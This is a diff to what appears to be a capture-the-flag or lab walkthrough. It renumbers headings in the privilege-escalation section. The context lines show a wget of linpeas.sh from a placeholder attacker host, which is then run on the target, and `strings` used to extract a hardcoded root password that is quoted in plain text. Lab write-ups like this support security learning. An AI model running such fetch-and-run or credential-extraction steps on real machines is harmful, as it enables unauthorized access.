@@ -125,7 +125,6 @@ cat /home/charles/local.txt && whoami && id && hostname && ip addr show
 
 ## 5. Privilege Escalation
 
-### 5.1. Local Enumeration
 Download and run `linpeas.sh` on the target machine to perform local enumeration:
 ```bash
 wget http://<ATTACKER_IP>:<PORT>/linpeas.sh -O linpeas.sh
@@ -135,7 +134,6 @@ chmod +x linpeas.sh
 Running `linpeas.sh` reveals a process running as root: `/usr/bin/password-store`
 ![Root process password-store found via linpeas](./assets/5-password-store-process.png)
 
-### 5.2. Escalation Path
 Running `strings` on `/usr/bin/password-store` reveals the `root` password:
 
 ```bash
@@ -149,7 +147,7 @@ Switching to root and enter the password `ClogKingpinInning731`:
 
 ---
 
-## 5. Post-Exploitation
+## 6. Post-Exploitation
 
 Proof.txt value:
 ```bash
